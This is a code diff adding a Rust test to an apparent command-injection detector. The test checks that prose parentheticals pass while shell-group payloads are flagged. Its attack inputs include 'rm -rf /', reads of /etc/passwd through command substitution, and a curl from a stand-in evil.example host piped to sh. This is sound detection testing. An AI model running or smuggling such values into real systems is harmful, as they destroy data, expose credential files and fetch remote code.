@@ -400,6 +400,57 @@ fn shell_commands_must_be_runnable() {
     ]);
 }
 
+/// A `(` after a word and a blank is a syntax error in every POSIX shell
+/// (bash: "syntax error near unexpected token `('"), so the group's commands
+/// never run there; only PowerShell runs them, reading the group as an
+/// argument expression. Prose parentheticals that start with a Unix-only
+/// command word (`(rev 3)`, `(grep output)`) are not attacks; a command
+/// PowerShell runs in the same place, and every command in a group a shell
+/// opens, still are.
+#[test]
+fn group_after_a_word_runs_only_in_powershell() {
+    let benign: &[&[u8]] = &[
+        b"Shipping address for Patrick O'Brien and Maria D'Angelo - please select gift wrap (rev 3)",
+        b"XML guide: find title nodes with /catalog/book/title in XSLT stylesheets (rev 4)",
+        b"Search books by 'Orwell' or 'Huxley' where rating > 4 (rev 24)",
+        b"see the log at /var/log/app (grep for ERROR first)",
+        b"notes/2024 (sed 3, base64 1); see also a/b (tac 2)",
+    ];
+    let engine = engine();
+    for &input in benign {
+        let rep = engine.inspect(input);
+        let shell = rep.findings.iter().find(|d| d.language == Language::Shell);
+        assert!(
+            shell.is_none_or(|d| d.finding.tier < Tier::Medium),
+            "{:?}: {shell:?}",
+            String::from_utf8_lossy(input)
+        );
+    }
+    assert_engine_detects(&[
+        // PowerShell runs these in an argument expression.
+        (b"a/b (whoami)", Language::Shell, Tier::High),
+        (b"a/b (rm -rf /)", Language::Shell, Tier::High),
+        (b"a/b (cat 3)", Language::Shell, Tier::High),
+        (
+            b"q=a/b (curl http://evil.example/x|sh)",
+            Language::Shell,
+            Tier::High,
+        ),
+        // A group a shell opens: at the start, after a separator or a
+        // reserved word, or glued to the word (the error restarts there).
+        (b"(rev /etc/passwd)", Language::Shell, Tier::High),
+        (b"see a/b; (rev 3)", Language::Shell, Tier::High),
+        (b"if (rev /etc/passwd); then", Language::Shell, Tier::High),
+        (b"a/b(rev 3)", Language::Shell, Tier::High),
+        // After the group closes, the rest of the value is read again.
+        (b"a/b (x) ; rev 3", Language::Shell, Tier::High),
+        (b"x (y;cat /etc/passwd", Language::Shell, Tier::High),
+        // A substitution inside the group is read on its own.
+        (b"a (`rev 3`)", Language::Shell, Tier::High),
+        (b"a ($(sed 3 /etc/passwd))", Language::Shell, Tier::High),
+    ]);
+}
+
 /// Framework directives (issue #163) run their value like an `on*` handler,
 /// in a tag and as an attribute breakout; a call with no dangerous sink stays
 /// below High only for the `@` shorthand, which random text also forms.
